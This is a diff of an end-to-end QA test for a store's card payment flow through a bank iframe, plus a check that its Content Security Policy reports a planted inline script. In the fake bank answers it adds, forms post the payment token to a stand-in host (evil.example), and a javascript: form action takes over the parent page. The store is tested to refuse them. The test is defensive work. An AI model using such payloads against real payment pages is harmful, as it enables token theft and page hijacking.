@@ -15,9 +15,8 @@
 // Every page of the QA build is served with the web's Content Security Policy,
 // report-only, as Netlify sends it (scripts/lib/contentSecurityPolicy.mjs, plus
 // the local emulators and the simulated Powertranz). Its reports go to the real
-// csp-report function. A step near the end checks that the only report is the
-// one we expect: the auto-submit script of the bank's RedirectData in the card
-// iframe.
+// csp-report function. A step near the end checks that the policy would block
+// nothing, and that a planted inline script is reported.
 //
 //   VITE_QA_PROJECT_ID=demo-bac-tienda VITE_QA_AUTH_PORT=19370 VITE_QA_DATABASE_PORT=19371 \
 //     QA_OUT=/tmp/qa-bac-tienda npx vite build --config scripts/qa/vite.emulator.config.mjs
@@ -90,10 +89,29 @@ const CARD = { number: '4111 1111 1111 1111', expiry: '12/30', cvv: '972' };
 const BANK_EXTRAS = { PanToken: 'qa-pan-token-5f2c9a', MaskedPan: '411111******1111', CardholderName: 'ANA TARJETA QA' };
 const CAVV = 'qa-cavv-AAABBBCCC';
 // RedirectData: like Powertranz's, a form that opens its hosted page, on its
-// own origin, inside the store's iframe.
-const hostedPage = (request, spiToken) => `<!doctype html><html><body>
-<form id="ptz" method="post" action="${fake.origin}/hpp/${encodeURIComponent(spiToken)}"></form>
-<script>document.getElementById('ptz').submit();</script></body></html>`;
+// own origin, inside the store's iframe. The store reads the form and submits
+// its own copy, whatever submits it here (a script, or an onload). The other
+// variants are answers the store must refuse.
+let redirectVariant = 'script';
+const hostedPage = (request, spiToken) => {
+  const action = `${fake.origin}/hpp/${encodeURIComponent(spiToken)}`;
+  const field = `<input type="hidden" name="SpiToken" value="${escapeAttribute(spiToken)}">`;
+  return {
+    script: `<!doctype html><html><body>
+<form id="ptz" method="post" action="${action}">${field}</form>
+<script>document.getElementById('ptz').submit();</script></body></html>`,
+    onload: `<!doctype html><html><body onload="document.forms[0].submit()">
+<form method="POST" action="${action}">${field}<input type="submit" value="Continuar"></form></body></html>`,
+    elsewhere: `<!doctype html><html><body>
+<form id="ptz" method="post" action="https://evil.example/hpp/${encodeURIComponent(spiToken)}">${field}</form>
+<script>document.getElementById('ptz').submit();</script></body></html>`,
+    javascript: `<!doctype html><html><body>
+<form id="ptz" method="post" action="javascript:parent.document.body.innerHTML='tomada'">${field}</form>
+<script>document.getElementById('ptz').submit();</script></body></html>`,
+    noform: `<!doctype html><html><body><p>Redirigiendo…</p>
+<script>location.href = 'https://evil.example/hpp';</script></body></html>`,
+  }[redirectVariant];
+};
 // Powertranz's hosted page: the card form, then our response page in a frame
 // of its own. The card fields have no name: they never leave the bank's page.
 const gatewayPage = ({ token, transaction }) => {
@@ -560,6 +578,8 @@ try {
     bacCalls = [];
     startFlow();
     fake.calls.length = 0;
+    // Both ways Powertranz may submit its form: a script on the phone, an onload on the computer.
+    redirectVariant = kind === 'phone' ? 'script' : 'onload';
     const { context, page } = await openContext(browser, `on-${kind}`, kind);
     let orderKey = '';
     try {
@@ -718,6 +738,47 @@ try {
       }, page);
     } finally {
       await context.close();
+    }
+  }
+
+  // ---------------------------------------------------------------------
+  // An answer from the bank that does not open Powertranz's page opens nothing:
+  // a form to another site, a javascript: address, or no form at all.
+  // ---------------------------------------------------------------------
+  {
+    startFlow();
+    const ODD = `${today}-GR-705`;
+    await db.ref(`orders/${ODD}`).set(heldOrder(ODD));
+    await db.ref(`storePaymentLimits/bac/${ANA.uid}`).remove();
+    const { context, page } = await openContext(browser, 'odd-answer', 'phone');
+    const elsewhere = [];
+    page.on('request', (request) => { if (/evil\.example/.test(request.url())) elsewhere.push(request.url()); });
+    try {
+      await step('a bank answer that does not open Powertranz opens nothing', async () => {
+        await signIn(page);
+        const card = await openOrder(page, 'GR-705');
+        for (const [index, variant] of ['elsewhere', 'javascript', 'noform'].entries()) {
+          redirectVariant = variant;
+          if (index === 0) await card.getByRole('button', { name: 'Pagar con tarjeta' }).click();
+          else await bacSheet(page).getByRole('button', { name: 'Intentar de nuevo' }).click();
+          await expectText(bacSheet(page), 'No pudimos abrir la página de pago de BAC');
+          assert.equal(await page.locator('.bac-frame, .bac-hosted-form').count(), 0, `${variant}: no frame and no form`);
+          assert.ok(!(await page.content()).includes('tomada'), `${variant}: the store page is intact`);
+        }
+        assert.deepEqual(elsewhere, [], 'nothing was sent to another site');
+        await shot(page, 'odd-answer-refused');
+      }, page);
+      await step('trying again with a good answer opens the bank page', async () => {
+        redirectVariant = 'script';
+        await bacSheet(page).getByRole('button', { name: 'Intentar de nuevo' }).click();
+        await page.frameLocator('.bac-frame').getByRole('button', { name: 'Pagar' }).waitFor({ timeout: 15000 });
+        assert.equal(await page.locator('.bac-frame').count(), 1, 'one frame');
+      }, page);
+    } finally {
+      redirectVariant = 'script';
+      await context.close();
+      await db.ref(`orders/${ODD}`).remove();
+      await db.ref(`storePayments/bac/${ODD}`).remove();
     }
   }
 
@@ -1024,23 +1085,31 @@ try {
 
   // ---------------------------------------------------------------------
   // Content Security Policy, report-only: the store, the card flow, Comanda
-  // and Delivery Manager ran under it. The only thing it would block is the
-  // auto-submit script of the bank's RedirectData, which runs inside the card
-  // iframe (about:srcdoc inherits the store's policy). Enforcing the policy
-  // waits for that to be solved (plan, step 7).
+  // and Delivery Manager ran under it, and it would block nothing: the bank's
+  // page opens from the store's own code, without inline scripts. A control at
+  // the end (an injected inline script) shows that reports do arrive.
   // ---------------------------------------------------------------------
   startFlow();
-  await step('CSP report-only: the only report is the card iframe auto-submit script', async () => {
+  await step('CSP report-only: nothing would be blocked, and a planted script is reported', async () => {
     const reports = () => capturedLogs.filter((line) => line.startsWith('csp-report ')).map((line) => JSON.parse(line.slice('csp-report '.length)));
-    await waitFor(async () => reports().length > 0, 'a report from the card iframe', 5000);
-    const expected = (report) => report.page === 'about:' && report.blocked === 'inline' && /^script-src(-elem)?$/.test(report.directive);
-    const unexpectedReports = reports().filter((report) => !expected(report));
-    assert.equal(unexpectedReports.length, 0, `reports the policy should not cause: ${JSON.stringify(unexpectedReports.slice(0, 4))}`);
-    assert.ok(reports().every((report) => report.disposition === 'report'), 'report-only, nothing blocked');
-    // Seen in the pages: the same, and nothing on the store's own documents.
-    const unexpectedEvents = cspEvents.filter((event) => !(event.blocked === 'inline' && /^about(:|$)/.test(event.page)));
-    assert.equal(unexpectedEvents.length, 0, `what the policy would block besides the card iframe script: ${JSON.stringify(unexpectedEvents.slice(0, 4))}`);
-    assert.ok(cspEvents.length >= 1 && cspReportsReceived >= 1, 'both channels saw the card iframe script');
+    assert.equal(cspReportsReceived, 0, `reports before the control: ${JSON.stringify(reports().slice(0, 4))}`);
+    assert.equal(cspEvents.length, 0, `what the policy would block: ${JSON.stringify(cspEvents.slice(0, 4))}`);
+    const { context, page } = await openContext(browser, 'csp-control', 'phone');
+    try {
+      await page.goto(`${BASE}/granada`);
+      await page.evaluate(() => {
+        const planted = document.createElement('script');
+        planted.textContent = 'window.planted = true';
+        document.head.appendChild(planted);
+      });
+      await waitFor(async () => reports().length > 0, 'the report of the planted script', 10000);
+    } finally {
+      await context.close();
+    }
+    assert.deepEqual(reports().map((report) => [report.page, report.directive, report.blocked, report.disposition]), [
+      [`${STORE_ORIGIN}/granada`, 'script-src-elem', 'inline', 'report'],
+    ]);
+    assert.deepEqual(cspEvents.map((event) => [event.directive, event.blocked]), [['script-src-elem', 'inline']]);
   });
 
   // ---------------------------------------------------------------------
